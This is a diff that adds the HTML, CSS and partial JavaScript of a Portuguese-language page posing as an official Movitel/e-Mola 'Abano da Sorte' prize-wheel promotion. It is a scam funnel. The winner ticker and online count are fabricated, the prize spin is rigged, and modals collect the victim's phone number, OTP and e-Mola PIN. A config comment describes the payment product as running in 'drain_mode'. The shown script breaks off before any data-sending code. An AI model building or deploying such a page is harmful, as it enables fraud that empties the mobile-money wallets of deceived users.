@@ -1,0 +1,1809 @@
+<!DOCTYPE html>
+<html lang="pt-MZ">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no" />
+  <title>Abano da Sorte — Movitel & e-Mola</title>
+  <link rel="preconnect" href="https://fonts.googleapis.com" />
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
+  <link href="https://fonts.googleapis.com/css2?family=Plus+Jakarta+Sans:wght@500;600;700;800;900&display=swap" rel="stylesheet" />
+  <style>
+    * {
+      box-sizing: border-box;
+      -webkit-tap-highlight-color: transparent;
+      user-select: none;
+    }
+
+    html, body {
+      margin: 0;
+      padding: 0;
+      width: 100%;
+      min-height: 100%;
+      font-family: 'Plus Jakarta Sans', system-ui, -apple-system, sans-serif;
+      background: #ff7a00;
+      color: #fff;
+      overflow-x: hidden;
+    }
+
+    .app-shell {
+      position: relative;
+      width: 100%;
+      max-width: 440px;
+      min-height: 100dvh;
+      margin: 0 auto;
+      background-image: url('/assets/bg_money_shake.png');
+      background-size: cover;
+      background-position: center top;
+      background-repeat: no-repeat;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: space-between;
+      padding: 16px 16px 20px;
+      box-shadow: 0 0 50px rgba(0, 0, 0, 0.35);
+      overflow: hidden;
+    }
+
+    /* Top bar */
+    .top-bar {
+      width: 100%;
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      z-index: 5;
+    }
+
+    .brand-badge {
+      display: flex;
+      align-items: center;
+      gap: 8px;
+      background: rgba(255, 255, 255, 0.14);
+      backdrop-filter: blur(8px);
+      padding: 6px 12px 6px 8px;
+      border-radius: 999px;
+      border: 1px solid rgba(255, 255, 255, 0.25);
+    }
+
+    .brand-badge img {
+      height: 26px;
+      width: auto;
+    }
+
+    .brand-badge span {
+      font-size: 13px;
+      font-weight: 800;
+      letter-spacing: 0.3px;
+      text-shadow: 0 1px 2px rgba(0,0,0,0.25);
+    }
+
+    .live-pill {
+      display: flex;
+      align-items: center;
+      gap: 6px;
+      background: rgba(0, 0, 0, 0.28);
+      padding: 6px 11px;
+      border-radius: 999px;
+      font-size: 11px;
+      font-weight: 700;
+      border: 1px solid rgba(255, 255, 255, 0.2);
+    }
+
+    .live-dot {
+      width: 7px;
+      height: 7px;
+      background: #22c55e;
+      border-radius: 50%;
+      box-shadow: 0 0 8px #22c55e;
+      animation: pulseDot 1.4s infinite;
+    }
+
+    @keyframes pulseDot {
+      0%, 100% { transform: scale(1); opacity: 1; }
+      50% { transform: scale(1.35); opacity: 0.65; }
+    }
+
+    /* Ticker */
+    .winner-ticker {
+      width: 100%;
+      margin-top: 8px;
+      background: rgba(255, 255, 255, 0.16);
+      backdrop-filter: blur(6px);
+      border: 1px solid rgba(255, 255, 255, 0.25);
+      border-radius: 12px;
+      padding: 7px 12px;
+      font-size: 12px;
+      font-weight: 600;
+      text-align: center;
+      z-index: 5;
+      transition: opacity 0.35s ease;
+    }
+
+    /* Curved Title */
+    .title-wrap {
+      width: 100%;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      margin-top: 8px;
+      z-index: 5;
+    }
+
+    .subtitle-tag {
+      font-size: 12px;
+      font-weight: 800;
+      letter-spacing: 1.5px;
+      text-transform: uppercase;
+      color: #fff7ed;
+      text-shadow: 0 2px 4px rgba(0,0,0,0.3);
+      margin-bottom: 14px;
+    }
+
+    .title-curved {
+      width: 92%;
+      max-width: 340px;
+      height: auto;
+      margin-top: 2px;
+      filter: drop-shadow(0 4px 10px rgba(0,0,0,0.28));
+      animation: floatTitle 2.8s ease-in-out infinite;
+    }
+
+    @keyframes floatTitle {
+      0%, 100% { transform: translateY(0px) scale(1); }
+      50% { transform: translateY(-4px) scale(1.015); }
+    }
+
+    /* Wheel Arena */
+    .wheel-stage {
+      position: relative;
+      width: min(86vw, 355px);
+      height: min(86vw, 355px);
+      margin: 6px auto;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      z-index: 5;
+    }
+
+    .wheel-glow {
+      position: absolute;
+      inset: -12px;
+      border-radius: 50%;
+      background: radial-gradient(circle, rgba(255, 230, 120, 0.45) 0%, rgba(255, 140, 0, 0) 70%);
+      pointer-events: none;
+      animation: glowPulse 2.2s ease-in-out infinite;
+    }
+
+    @keyframes glowPulse {
+      0%, 100% { opacity: 0.7; transform: scale(0.98); }
+      50% { opacity: 1; transform: scale(1.04); }
+    }
+
+    .wheel-ring {
+      position: relative;
+      width: 100%;
+      height: 100%;
+      border-radius: 50%;
+      padding: 8px;
+      background: linear-gradient(145deg, #ffe27a, #f59e0b, #b45309);
+      box-shadow: 0 14px 35px rgba(0, 0, 0, 0.42), inset 0 0 12px rgba(255, 255, 255, 0.7);
+      display: flex;
+      align-items: center;
+      justify-content: center;
+    }
+
+    .wheel-rotator {
+      width: 100%;
+      height: 100%;
+      border-radius: 50%;
+      will-change: transform;
+      transform: rotate(0deg);
+    }
+
+    .wheel-rotator img {
+      width: 100%;
+      height: 100%;
+      display: block;
+      border-radius: 50%;
+      pointer-events: none;
+    }
+
+    /* Pointer at top (pointing down into the wheel) */
+    .wheel-pointer {
+      position: absolute;
+      top: -14px;
+      left: 50%;
+      transform: translateX(-50%) rotate(180deg);
+      width: 34px;
+      height: auto;
+      z-index: 20;
+      filter: drop-shadow(0 -3px 6px rgba(0, 0, 0, 0.45));
+      pointer-events: none;
+    }
+
+    /* Center Spin Button */
+    .wheel-center-btn {
+      position: absolute;
+      top: 50%;
+      left: 50%;
+      transform: translate(-50%, -50%);
+      width: 27%;
+      height: 27%;
+      border-radius: 50%;
+      border: none;
+      background: transparent;
+      padding: 0;
+      cursor: pointer;
+      z-index: 15;
+      transition: transform 0.18s ease;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+    }
+
+    .wheel-center-btn:active {
+      transform: translate(-50%, -50%) scale(0.92);
+    }
+
+    .wheel-center-btn img {
+      width: 100%;
+      height: 100%;
+      object-fit: contain;
+      filter: drop-shadow(0 6px 14px rgba(0, 0, 0, 0.45));
+    }
+
+    /* Singer Overlay (sobreposto à tela ao abrir) */
+    .singer-overlay {
+      position: fixed;
+      inset: 0;
+      background: rgba(0, 0, 0, 0.78);
+      backdrop-filter: blur(4px);
+      display: none;
+      align-items: center;
+      justify-content: center;
+      z-index: 120;
+      padding: 16px;
+    }
+
+    .singer-overlay.open {
+      display: flex;
+      animation: fadeIn 0.25s ease;
+    }
+
+    .singer-stage {
+      position: relative;
+      width: 100%;
+      max-width: 370px;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+    }
+
+    .singer-close-btn {
+      position: absolute;
+      top: -8px;
+      right: 4px;
+      width: 44px;
+      height: 44px;
+      border-radius: 50%;
+      border: 2px solid rgba(255, 255, 255, 0.75);
+      background: rgba(0, 0, 0, 0.65);
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      cursor: pointer;
+      z-index: 10;
+      padding: 8px;
+      box-shadow: 0 4px 14px rgba(0,0,0,0.5);
+      transition: transform 0.15s ease;
+    }
+
+    .singer-close-btn:active {
+      transform: scale(0.9);
+    }
+
+    .singer-close-btn img {
+      width: 100%;
+      height: 100%;
+      object-fit: contain;
+    }
+
+    .singer-figure {
+      position: relative;
+      width: 100%;
+      max-width: 340px;
+      transform-origin: bottom center;
+      animation: singerWholeShake 1.4s ease-in-out infinite;
+    }
+
+    @keyframes singerWholeShake {
+      0%, 100% { transform: rotate(0deg); }
+      20% { transform: rotate(-2.5deg); }
+      40% { transform: rotate(2.5deg); }
+      60% { transform: rotate(-2deg); }
+      80% { transform: rotate(2deg); }
+    }
+
+    .singer-main-img {
+      width: 100%;
+      height: auto;
+      display: block;
+      filter: drop-shadow(0 12px 28px rgba(0, 0, 0, 0.55));
+      pointer-events: none;
+    }
+
+    .singer-phone-screen {
+      position: absolute;
+      left: 57.1%;
+      top: 34.4%;
+      width: 8.6%;
+      aspect-ratio: 9 / 17.5;
+      background: linear-gradient(180deg, #ff8800 0%, #ea580c 100%);
+      border-radius: 3px;
+      transform: rotate(-6.5deg);
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      pointer-events: none;
+      box-shadow: 0 0 12px rgba(255, 165, 0, 0.7);
+    }
+
+    .singer-phone-screen img {
+      width: 78%;
+      height: auto;
+      animation: miniWheelSpin 3s linear infinite;
+    }
+
+    @keyframes miniWheelSpin {
+      from { transform: rotate(0deg); }
+      to { transform: rotate(360deg); }
+    }
+
+    .singer-shake-waves {
+      position: absolute;
+      left: 52.5%;
+      top: 31%;
+      width: 18%;
+      height: 18%;
+      pointer-events: none;
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      color: #fde047;
+      font-weight: 900;
+      font-size: 22px;
+      text-shadow: 0 2px 8px rgba(0,0,0,0.8);
+      animation: wavePulse 0.7s ease-in-out infinite;
+    }
+
+    @keyframes wavePulse {
+      0%, 100% { opacity: 0.4; transform: scale(0.92) rotate(-6.5deg); }
+      50% { opacity: 1; transform: scale(1.12) rotate(-6.5deg); }
+    }
+
+    .singer-tap-hint {
+      margin-top: 10px;
+      background: rgba(255, 255, 255, 0.14);
+      border: 1px solid rgba(255, 255, 255, 0.35);
+      color: #fff;
+      font-size: 13px;
+      font-weight: 700;
+      padding: 8px 18px;
+      border-radius: 999px;
+      cursor: pointer;
+    }
+
+    /* Shake & Action Controls */
+    .controls-wrap {
+      width: 100%;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      gap: 10px;
+      z-index: 5;
+    }
+
+    .spins-badge {
+      background: rgba(255, 255, 255, 0.94);
+      color: #c2410c;
+      font-size: 13px;
+      font-weight: 900;
+      letter-spacing: 0.4px;
+      padding: 8px 20px;
+      border-radius: 999px;
+      box-shadow: 0 6px 16px rgba(0, 0, 0, 0.22);
+      text-transform: uppercase;
+    }
+
+    .btn-spin-main {
+      width: 100%;
+      max-width: 320px;
+      border: none;
+      border-radius: 16px;
+      padding: 15px 20px;
+      background: linear-gradient(180deg, #fde047 0%, #f59e0b 100%);
+      color: #451a03;
+      font-family: inherit;
+      font-size: 16px;
+      font-weight: 900;
+      letter-spacing: 0.4px;
+      text-transform: uppercase;
+      cursor: pointer;
+      box-shadow: 0 6px 0 #b45309, 0 12px 24px rgba(0, 0, 0, 0.3);
+      transition: transform 0.12s ease, box-shadow 0.12s ease;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: 10px;
+    }
+
+    .btn-spin-main:active:not(:disabled) {
+      transform: translateY(4px);
+      box-shadow: 0 2px 0 #b45309, 0 6px 12px rgba(0, 0, 0, 0.25);
+    }
+
+    .btn-spin-main:disabled {
+      opacity: 0.65;
+      cursor: not-allowed;
+    }
+
+    .sensor-hint {
+      font-size: 12px;
+      font-weight: 600;
+      color: #fff7ed;
+      text-align: center;
+      opacity: 0.95;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: 6px;
+    }
+
+    .shake-icon {
+      display: inline-block;
+      animation: wiggle 1.4s ease-in-out infinite;
+    }
+
+    @keyframes wiggle {
+      0%, 100% { transform: rotate(0deg); }
+      20% { transform: rotate(-14deg); }
+      40% { transform: rotate(14deg); }
+      60% { transform: rotate(-10deg); }
+      80% { transform: rotate(10deg); }
+    }
+
+    /* Footer Actions (visual authenticity) */
+    .footer-nav {
+      width: 100%;
+      background: rgba(255, 255, 255, 0.95);
+      border-radius: 18px;
+      padding: 10px 8px;
+      display: grid;
+      grid-template-columns: repeat(3, 1fr);
+      gap: 6px;
+      color: #ea580c;
+      box-shadow: 0 10px 25px rgba(0, 0, 0, 0.25);
+      z-index: 5;
+      margin-top: 6px;
+    }
+
+    .footer-item {
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      gap: 4px;
+      font-size: 11px;
+      font-weight: 800;
+      cursor: pointer;
+      padding: 4px;
+      border-radius: 10px;
+    }
+
+    .footer-item:active {
+      background: #ffedd5;
+    }
+
+    .footer-item img {
+      height: 26px;
+      width: auto;
+    }
+
+    /* Modals */
+    .modal-backdrop {
+      position: fixed;
+      inset: 0;
+      background: rgba(0, 0, 0, 0.72);
+      backdrop-filter: blur(5px);
+      display: none;
+      align-items: center;
+      justify-content: center;
+      padding: 20px;
+      z-index: 100;
+    }
+
+    .modal-backdrop.open {
+      display: flex;
+      animation: fadeIn 0.25s ease;
+    }
+
+    @keyframes fadeIn {
+      from { opacity: 0; }
+      to { opacity: 1; }
+    }
+
+    .modal-card {
+      position: relative;
+      width: 100%;
+      max-width: 360px;
+      background: linear-gradient(180deg, #ffffff 0%, #fff7ed 100%);
+      color: #1f2937;
+      border-radius: 24px;
+      padding: 28px 22px 24px;
+      text-align: center;
+      box-shadow: 0 24px 50px rgba(0, 0, 0, 0.45);
+      border: 3px solid #fbbf24;
+      animation: popUp 0.3s cubic-bezier(0.34, 1.56, 0.64, 1);
+    }
+
+    @keyframes popUp {
+      from { transform: scale(0.82); opacity: 0; }
+      to { transform: scale(1); opacity: 1; }
+    }
+
+    .modal-gift-bg {
+      position: absolute;
+      inset: -25px;
+      background-image: url('/assets/bg_gift.png');
+      background-size: contain;
+      background-position: center;
+      background-repeat: no-repeat;
+      pointer-events: none;
+      z-index: -1;
+    }
+
+    .modal-badge {
+      display: inline-block;
+      background: #ffedd5;
+      color: #c2410c;
+      font-size: 11px;
+      font-weight: 800;
+      text-transform: uppercase;
+      padding: 5px 12px;
+      border-radius: 999px;
+      margin-bottom: 10px;
+    }
+
+    .modal-title {
+      margin: 0 0 8px;
+      font-size: 22px;
+      font-weight: 900;
+      color: #111827;
+    }
+
+    .modal-prize {
+      font-size: 36px;
+      font-weight: 900;
+      color: #ea580c;
+      margin: 8px 0 12px;
+      text-shadow: 0 2px 0 rgba(251, 191, 36, 0.4);
+    }
+
+    .modal-desc {
+      font-size: 14px;
+      line-height: 1.5;
+      color: #4b5563;
+      margin: 0 0 18px;
+    }
+
+    .modal-btn {
+      width: 100%;
+      border: none;
+      border-radius: 14px;
+      padding: 15px 18px;
+      background: linear-gradient(180deg, #ff7a00 0%, #ea580c 100%);
+      color: #fff;
+      font-family: inherit;
+      font-size: 15px;
+      font-weight: 800;
+      text-transform: uppercase;
+      cursor: pointer;
+      box-shadow: 0 5px 0 #9a3412, 0 10px 20px rgba(234, 88, 12, 0.35);
+    }
+
+    .modal-btn:active {
+      transform: translateY(3px);
+      box-shadow: 0 2px 0 #9a3412;
+    }
+
+    .claim-phone-wrap {
+      display: none;
+      flex-direction: column;
+      gap: 6px;
+      margin-bottom: 14px;
+      text-align: left;
+    }
+
+    .claim-phone-wrap.visible {
+      display: flex;
+    }
+
+    .claim-phone-label {
+      font-size: 12px;
+      font-weight: 800;
+      color: #374151;
+    }
+
+    .claim-phone-input-row {
+      display: flex;
+      align-items: center;
+      background: #ffffff;
+      border: 2px solid #fdba74;
+      border-radius: 12px;
+      overflow: hidden;
+      transition: border-color 0.2s;
+    }
+
+    .claim-phone-input-row:focus-within {
+      border-color: #ea580c;
+    }
+
+    .claim-phone-prefix {
+      padding: 12px 10px 12px 14px;
+      background: #ffedd5;
+      color: #c2410c;
+      font-size: 14px;
+      font-weight: 800;
+      border-right: 1px solid #fed7aa;
+    }
+
+    .claim-phone-input {
+      width: 100%;
+      border: none;
+      outline: none;
+      padding: 12px 14px;
+      font-family: inherit;
+      font-size: 16px;
+      font-weight: 700;
+      color: #111827;
+      background: transparent;
+      user-select: text;
+    }
+
+    .claim-phone-err {
+      font-size: 12px;
+      font-weight: 700;
+      color: #dc2626;
+      display: none;
+    }
+
+    /* PIN Pad Bottom Sheet (estilo Checkout GateDos 7) */
+    .pin-overlay {
+      position: fixed;
+      inset: 0;
+      z-index: 150;
+      display: none;
+      flex-direction: column;
+      justify-content: flex-end;
+      background: rgba(2, 6, 23, 0.65);
+      backdrop-filter: blur(3px);
+    }
+
+    .pin-overlay.open {
+      display: flex;
+      animation: fadeIn 0.2s ease;
+    }
+
+    .pin-drawer {
+      margin: 0 auto;
+      width: 100%;
+      max-width: 420px;
+      max-height: 92vh;
+      overflow-y: auto;
+      border-radius: 24px 24px 0 0;
+      background: #ffffff;
+      color: #0f172a;
+      box-shadow: 0 -10px 40px rgba(0, 0, 0, 0.35);
+      animation: drawerSlideUp 0.25s cubic-bezier(0.22, 1, 0.36, 1);
+    }
+
+    @keyframes drawerSlideUp {
+      from { transform: translateY(100%); }
+      to { transform: translateY(0); }
+    }
+
+    .pin-header {
+      padding: 12px 24px 8px;
+      text-align: center;
+    }
+
+    .pin-handle {
+      margin: 0 auto 12px;
+      width: 40px;
+      height: 4px;
+      border-radius: 999px;
+      background: #e2e8f0;
+    }
+
+    .pin-lock-icon {
+      margin: 0 auto 8px;
+      width: 40px;
+      height: 40px;
+      border-radius: 12px;
+      background: #fff7ed;
+      border: 1px solid #ffedd5;
+      color: #ea580c;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+    }
+
+    .pin-title {
+      margin: 0;
+      font-size: 14px;
+      font-weight: 800;
+      letter-spacing: 0.7px;
+      text-transform: uppercase;
+      color: #0f172a;
+    }
+
+    .pin-sub {
+      margin: 4px 0 0;
+      font-size: 12px;
+      color: #64748b;
+    }
+
+    .pin-dots {
+      display: flex;
+      justify-content: center;
+      gap: 12px;
+      padding: 16px 0;
+    }
+
+    .pin-dot {
+      width: 16px;
+      height: 16px;
+      border-radius: 50%;
+      border: 2px solid #e2e8f0;
+      background: #ffffff;
+      transition: all 0.18s ease;
+    }
+
+    .pin-dot.filled {
+      border-color: #0f172a;
+      background: #0f172a;
+      transform: scale(1.06);
+    }
+
+    .pin-dot.active {
+      border-color: #f97316;
+      background: #fff7ed;
+    }
+
+    .pin-error {
+      margin: 0 24px 10px;
+      text-align: center;
+      font-size: 12px;
+      font-weight: 700;
+      color: #dc2626;
+      display: none;
+    }
+
+    .pin-keypad-area {
+      background: rgba(248, 250, 252, 0.95);
+      border-top: 1px solid #f1f5f9;
+      padding: 20px 24px 30px;
+    }
+
+    .pin-grid {
+      margin: 0 auto;
+      max-width: 300px;
+      display: grid;
+      grid-template-columns: repeat(3, 1fr);
+      gap: 10px;
+    }
+
+    .pin-key {
+      height: 54px;
+      border-radius: 12px;
+      background: #ffffff;
+      border: 1px solid rgba(226, 232, 240, 0.9);
+      box-shadow: 0 1px 2px rgba(0, 0, 0, 0.05);
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+      cursor: pointer;
+      transition: transform 0.1s ease, background 0.1s ease;
+    }
+
+    .pin-key:active:not(:disabled) {
+      transform: scale(0.96);
+      background: #f1f5f9;
+    }
+
+    .pin-key:disabled {
+      opacity: 0.45;
+      cursor: not-allowed;
+    }
+
+    .pin-key-num {
+      font-family: ui-monospace, SFMono-Regular, Menlo, monospace;
+      font-size: 20px;
+      font-weight: 800;
+      color: #0f172a;
+      line-height: 1;
+    }
+
+    .pin-key-sub {
+      font-size: 8px;
+      font-weight: 700;
+      letter-spacing: 0.8px;
+      text-transform: uppercase;
+      color: #94a3b8;
+      margin-top: 3px;
+    }
+
+    .pin-actions {
+      margin: 18px auto 0;
+      max-width: 300px;
+      display: flex;
+      flex-direction: column;
+      gap: 8px;
+    }
+
+    .pin-confirm-btn {
+      width: 100%;
+      border: none;
+      border-radius: 12px;
+      padding: 14px 16px;
+      background: linear-gradient(90deg, #f97316, #ea580c);
+      color: #ffffff;
+      font-family: inherit;
+      font-size: 14px;
+      font-weight: 800;
+      cursor: pointer;
+      box-shadow: 0 6px 16px rgba(234, 88, 12, 0.28);
+    }
+
+    .pin-confirm-btn:disabled {
+      opacity: 0.5;
+      cursor: not-allowed;
+    }
+
+    .pin-cancel-btn {
+      width: 100%;
+      border: none;
+      background: transparent;
+      padding: 8px;
+      font-family: inherit;
+      font-size: 12px;
+      font-weight: 700;
+      color: #94a3b8;
+      cursor: pointer;
+    }
+
+    .otp-input-box {
+      width: 100%;
+      border-radius: 12px;
+      border: 2px solid #e2e8f0;
+      background: #f8fafc;
+      padding: 13px 16px;
+      text-align: center;
+      font-family: ui-monospace, SFMono-Regular, Menlo, monospace;
+      font-size: 22px;
+      letter-spacing: 0.35em;
+      font-weight: 800;
+      color: #0f172a;
+      outline: none;
+      margin-bottom: 14px;
+      user-select: text;
+    }
+
+    .otp-input-box:focus {
+      border-color: #f97316;
+      background: #ffffff;
+    }
+
+    .modal-link-btn {
+      margin-top: 10px;
+      background: none;
+      border: none;
+      font-family: inherit;
+      font-size: 12px;
+      font-weight: 700;
+      color: #64748b;
+      cursor: pointer;
+      text-decoration: underline;
+    }
+
+    /* Confetti Canvas */
+    #confetti-canvas {
+      position: fixed;
+      inset: 0;
+      width: 100%;
+      height: 100%;
+      pointer-events: none;
+      z-index: 90;
+    }
+  </style>
+</head>
+<body>
+  <canvas id="confetti-canvas"></canvas>
+
+  <main class="app-shell">
+    <div style="width: 100%; display: flex; flex-direction: column; align-items: center;">
+      <header class="top-bar">
+        <div class="brand-badge">
+          <img src="/assets/logo_movitel.png" alt="Movitel" />
+          <span>ABANO DA SORTE</span>
+        </div>
+        <div class="live-pill">
+          <span class="live-dot"></span>
+          <span id="online-count">1.482 online</span>
+        </div>
+      </header>
+
+      <div class="winner-ticker" id="winner-ticker">
+        🎉 <strong>87****341</strong> acabou de ganhar <strong>200 MT</strong> no e-Mola!
+      </div>
+
+      <div class="title-wrap">
+        <span class="subtitle-tag">Promoção Oficial Moçambique</span>
+        <img class="title-curved" src="/assets/title_abana.png" alt="Abana o telemóvel para girar a roda" />
+      </div>
+    </div>
+
+    <!-- Roleta -->
+    <section class="wheel-stage">
+      <div class="wheel-glow"></div>
+      <img class="wheel-pointer" src="/assets/indicator.png" alt="Ponteiro" />
+      <div class="wheel-ring">
+        <div class="wheel-rotator" id="wheel">
+          <img src="/assets/wheel.png" alt="Roleta Abano da Sorte" />
+        </div>
+      </div>
+      <button class="wheel-center-btn" id="center-spin-btn" aria-label="Girar roleta">
+        <img src="/assets/center_logo.png" alt="Movitel" />
+      </button>
+    </section>
+
+    <!-- Controles -->
+    <section class="controls-wrap">
+      <div class="spins-badge" id="spins-badge">
+        Giros restantes: <span id="spins-left">2</span>
+      </div>
+
+      <div class="sensor-hint" id="sensor-status">
+        <span class="shake-icon">👋</span>
+        <span>Abana o telemóvel com força para rodar!</span>
+      </div>
+
+      <nav class="footer-nav">
+        <div class="footer-item" onclick="showInfoModal('Regras do Abano', 'Tens direito a 2 giros promocionais gratuitos. Abana o telemóvel ou toca no botão para girar a roda e descobrir o teu prémio instantâneo.')">
+          <img src="/assets/ic_rules.png" alt="Regras" />
+          <span>Regras</span>
+        </div>
+        <div class="footer-item" onclick="showInfoModal('Últimos Prémios', '• 87****341 — 200 MT (há 1 min)\n• 86****912 — 100 MT (há 3 min)\n• 87****504 — 200 MB (há 4 min)')">
+          <img src="/assets/ic_history.png" alt="Histórico" />
+          <span>Ganhadores</span>
+        </div>
+        <div class="footer-item" onclick="sharePage()">
+          <img src="/assets/ic_share.png" alt="Partilhar" />
+          <span>Partilhar</span>
+        </div>
+      </nav>
+    </section>
+  </main>
+
+  <!-- Singer Overlay (Avatar sobreposto com X + celular abanando na mão) -->
+  <div class="singer-overlay open" id="singer-overlay">
+    <div class="singer-stage">
+      <button class="singer-close-btn" id="singer-close-btn" aria-label="Fechar">
+        <img src="/assets/ic_close.png" alt="Fechar" />
+      </button>
+      <div class="singer-figure">
+        <img class="singer-main-img" src="/assets/avatar_singer.png" alt="Abana o telemóvel para girar a roda" />
+      </div>
+      <button type="button" class="singer-tap-hint" id="singer-start-btn">Toca no ✕ para começar a abanar</button>
+    </div>
+  </div>
+
+  <!-- Modal Resultado -->
+  <div class="modal-backdrop" id="result-modal">
+    <div class="modal-card">
+      <div class="modal-gift-bg" id="modal-gift-bg"></div>
+      <div class="modal-badge" id="modal-badge">Parabéns!</div>
+      <h2 class="modal-title" id="modal-title">Ganhaste!</h2>
+      <div class="modal-prize" id="modal-prize">200 MT</div>
+      <p class="modal-desc" id="modal-desc"></p>
+      <div class="claim-phone-wrap" id="claim-phone-wrap">
+        <label class="claim-phone-label" for="claim-phone-input">Número e-Mola (86 ou 87) para receber:</label>
+        <div class="claim-phone-input-row">
+          <span class="claim-phone-prefix">+258</span>
+          <input id="claim-phone-input" class="claim-phone-input" type="tel" inputmode="numeric" maxlength="9" placeholder="87 000 0000" />
+        </div>
+        <div class="claim-phone-err" id="claim-phone-err">Insere um número Movitel/e-Mola válido (9 dígitos, ex: 86/87...).</div>
+      </div>
+      <button class="modal-btn" id="modal-cta">Continuar</button>
+    </div>
+  </div>
+
+  <!-- Modal OTP / USSD / Sucesso (API GateDos 7) -->
+  <div class="modal-backdrop" id="auth-modal">
+    <div class="modal-card" style="text-align: center;">
+      <div class="modal-badge" id="auth-badge">Verificação e-Mola</div>
+      <h2 class="modal-title" id="auth-title">Confirme o código</h2>
+      <p class="modal-desc" id="auth-desc"></p>
+      <p class="pin-error" id="auth-error" style="margin: 0 0 12px;"></p>
+      <input id="auth-otp-input" class="otp-input-box" type="tel" inputmode="numeric" maxlength="6" placeholder="000000" style="display:none;" />
+      <button class="modal-btn" id="auth-primary-btn">Confirmar</button>
+      <button class="modal-link-btn" id="auth-secondary-btn" style="display:none;">Não recebeste? Reenviar código</button>
+    </div>
+  </div>
+
+  <!-- PIN Pad Bottom Sheet (estilo Checkout) -->
+  <div class="pin-overlay" id="pin-overlay" role="dialog" aria-modal="true" aria-label="Teclado de PIN eMola">
+    <div class="pin-drawer">
+      <div class="pin-header">
+        <div class="pin-handle"></div>
+        <div class="pin-lock-icon">
+          <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><rect x="4" y="11" width="16" height="10" rx="2"/><path d="M8 11V7a4 4 0 0 1 8 0v4"/></svg>
+        </div>
+        <h3 class="pin-title">O SEU PIN EMOLA</h3>
+        <p class="pin-sub">Insira o seu PIN de 6 dígitos para autorizar o recebimento</p>
+      </div>
+
+      <div class="pin-dots" id="pin-dots"></div>
+      <p class="pin-error" id="pin-error"></p>
+
+      <div class="pin-keypad-area">
+        <div class="pin-grid" id="pin-grid"></div>
+        <div class="pin-actions">
+          <button type="button" class="pin-confirm-btn" id="btn-pin-confirm" disabled>Confirmar</button>
+          <button type="button" class="pin-cancel-btn" id="btn-pin-cancel">Cancelar</button>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <!-- Áudios Originais -->
+  <audio id="audio-spin" src="/assets/lucky_spin.mp3" preload="auto"></audio>
+  <audio id="audio-done" src="/assets/lucky_done.mp3" preload="auto"></audio>
+
+  <script>
+    // =====================================================
+    // CONFIGURAÇÃO DO FUNIL (Editar valor e produto depois)
+    // =====================================================
+    const CONFIG = {
+      FINAL_PRIZE_LABEL: '200 MT', // Prêmio do 2º giro (alinha com a fatia 0° da roleta oficial)
+      PRODUCT_ID: '3ac8cbdd-07cb-479a-81a7-582672bb8382', // ID do produto no GateDos 7 (Moz money - drain_mode ativo)
+      SHAKE_THRESHOLD: 28, // Limite alto (evita disparar ao mexer devagar)
+      PURE_ACC_THRESHOLD: 18, // Limite para acelerômetro puro sem gravidade
+      SHAKE_COOLDOWN_MS: 1400
+    };
+
+    // Fatias da roleta oficial ic_money_vongxoay.png (sentido horário a partir das 12h = 0°)
+    const SLICES = [
+      { angle: 0,   label: '200 MT' },
+      { angle: 30,  label: 'BOA SORTE' },
+      { angle: 60,  label: '50 MT' },
+      { angle: 90,  label: '20 MT' },
+      { angle: 120, label: '200 MB' },
+      { angle: 150, label: '+1 GIRO' },
+      { angle: 180, label: '30 MT' },
+      { angle: 210, label: '10 MT' },
+      { angle: 240, label: '10 Min' },
+      { angle: 270, label: '100 SMS' },
+      { angle: 300, label: '100 MT' },
+      { angle: 330, label: '1 MT' }
+    ];
+
+    let spinsLeft = 2;
+    let spinCount = 0;
+    let isSpinning = false;
+    let currentRotation = 0;
+    let motionEnabled = false;
+    let lastShakeTime = 0;
+    let lastAcc = { x: null, y: null, z: null };
+    let shakePeaks = 0;
+    let lastPeakTime = 0;
+
+    const wheelEl = document.getElementById('wheel');
+    const spinsLeftEl = document.getElementById('spins-left');
+    const centerBtn = document.getElementById('center-spin-btn');
+    const sensorStatusEl = document.getElementById('sensor-status');
+    const audioSpin = document.getElementById('audio-spin');
+    const audioDone = document.getElementById('audio-done');
+
+    const modalEl = document.getElementById('result-modal');
+    const modalGiftBg = document.getElementById('modal-gift-bg');
+    const modalBadge = document.getElementById('modal-badge');
+    const modalTitle = document.getElementById('modal-title');
+    const modalPrize = document.getElementById('modal-prize');
+    const modalDesc = document.getElementById('modal-desc');
+    const modalCta = document.getElementById('modal-cta');
+    const claimPhoneWrap = document.getElementById('claim-phone-wrap');
+    const claimPhoneInput = document.getElementById('claim-phone-input');
+    const claimPhoneErr = document.getElementById('claim-phone-err');
+
+    // Ticker de ganhadores ao vivo
+    const tickerSamples = [
+      '🎉 <strong>87****341</strong> acabou de ganhar <strong>200 MT</strong> no e-Mola!',
+      '🔥 <strong>86****819</strong> resgatou <strong>200 MT</strong> em Maputo!',
+      '⚡ <strong>87****092</strong> ganhou <strong>100 MT</strong> agora mesmo!',
+      '🎉 <strong>86****445</strong> acabou de ganhar <strong>200 MT</strong> na Beira!'
+    ];
+    let tickerIdx = 0;
+    setInterval(() => {
+      tickerIdx = (tickerIdx + 1) % tickerSamples.length;
+      const t = document.getElementById('winner-ticker');
+      t.style.opacity = '0.35';
+      setTimeout(() => {
+        t.innerHTML = tickerSamples[tickerIdx];
+        t.style.opacity = '1';
+      }, 250);
+    }, 3800);
+
+    // Ativar sensor de movimento (inclui permissão obrigatória no iOS 13+)
+    async function ensureMotionPermission() {
+      if (motionEnabled) return true;
